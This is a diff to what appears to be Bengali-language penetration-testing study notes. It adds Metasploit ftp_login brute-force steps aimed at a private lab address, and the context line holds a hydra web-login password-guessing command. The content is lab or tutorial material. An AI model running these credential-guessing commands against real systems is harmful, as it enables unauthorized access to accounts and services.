@@ -343,6 +343,64 @@ HTTP POST Form (ওয়েব লগইন পেজ)
 ```bash
 hydra -l admin -P passwords.txt example.com http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid credentials"
 ```
+## 2. Metasploit Framwork ##
+
+```bash
+nmap -sV -p 21 192.168.142.129
+```
+```bash
+msfconsole
+msfconsole -q
+```
+```bash
+search ftp_login
+```
+```bash
+use 0
+auxiliary/scanner/ftp/ftp_login
+```
+```bash
+show options
+info
+```
+```bash
+set RHOSTS 192.168.142.129
+```
+```bash
+set RPORT 21
+```
+```bash
+set LHOST 192.168.142.128
+```
+```bash
+set LPORT 4444
+```
+```bash
+set USER_FILE /home/kali/Desktop/Metasploit_2/usernames.txt
+```
+```bash
+set PASS_FILE /home/kali/Desktop/Metasploit_2/Passwords.txt
+```
+```bash
+set USER_AS_PASS true
+```
+```bash
+exploit
+run
+```
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
